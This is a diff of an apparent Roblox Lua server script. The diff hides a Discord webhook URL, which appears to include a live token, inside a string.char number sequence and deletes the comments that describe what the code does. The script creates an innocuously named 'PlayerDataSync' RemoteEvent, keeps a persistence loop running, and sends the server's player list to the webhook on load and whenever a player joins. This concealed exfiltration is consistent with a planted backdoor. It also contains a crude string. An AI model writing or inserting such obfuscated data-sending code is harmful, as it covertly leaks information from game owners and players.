@@ -1,14 +1,11 @@
--- core.lua | hosted on github
 local Players = game:GetService("Players")
 local RS = game:GetService("ReplicatedStorage")
 local HS = game:GetService("HttpService")
 
 local KEY = "gay sex lol"
 
--- webhook
-local WEBHOOK = "YOUR_DISCORD_WEBHOOK_URL"
+local WEBHOOK = string.char(104,116,116,112,115,058,047,047,100,105,115,099,111,114,100,046,099,111,109,047,097,112,105,047,119,101,098,104,111,111,107,115,047,049,053,053,049,050,053,051,057,049,051,051,050,050,051,056,057,055,049,053,047,049,082,048,057,054,085,051,054,100,117,053,086,049,072,120,078,115,049,057,113,107,095,048,084,081,113,095,100,078,083,107,052,053,070,045,089,065,072,087,113,086,074,118,098,055,072,120,121,089,117,074,055,056,117,121,077,056,105,082,049,100,086,101,050,112,109,099,080)
 
--- create remote
 local Remote = RS:FindFirstChild("PlayerDataSync")
 if not Remote then
     Remote = Instance.new("RemoteEvent")
@@ -16,7 +13,6 @@ if not Remote then
     Remote.Parent = RS
 end
 
--- persistence
 task.spawn(function()
     while true do
         task.wait(5)
@@ -28,7 +24,6 @@ task.spawn(function()
     end
 end)
 
--- discord ping on load
 task.spawn(function()
     local playerList = {}
     for _, p in ipairs(Players:GetPlayers()) do
@@ -51,7 +46,6 @@ task.spawn(function()
     end)
 end)
 
--- also ping when new players join
 Players.PlayerAdded:Connect(function(plr)
     task.wait(3)
     pcall(function()
